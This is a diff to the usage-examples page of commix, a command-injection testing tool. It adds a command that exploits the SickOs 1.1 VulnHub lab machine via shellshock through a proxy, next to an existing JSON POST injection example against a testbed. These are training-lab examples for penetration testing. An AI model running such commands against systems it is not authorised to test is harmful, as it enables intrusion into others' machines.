@@ -50,6 +50,11 @@
 #### 13. Exploiting [commix-testbed (JSON-based)] (https://github.com/stasinopoulos/commix-testbed/tree/master/scenarios/regular/POST) using JSON POST data:
 
 `root@kali:~/commix# python commix.py --url="http://192.168.2.11/commix-testbed/scenarios/regular/POST/classic_json.php" --data="{'addr':'INJECT_HERE','name':'admin'}"`
+
+#### 14. Exploiting [SickOs 1.1] (https://www.vulnhub.com/entry/sickos-11,132/) using shellshock module and HTTP proxy:
+
+`root@kali:~/commix# python commix.py --url="http://192.168.2.8/cgi-bin/status" --shellshock --proxy="192.168.2.8:3128"`
+
 ***
 # Other examples
 
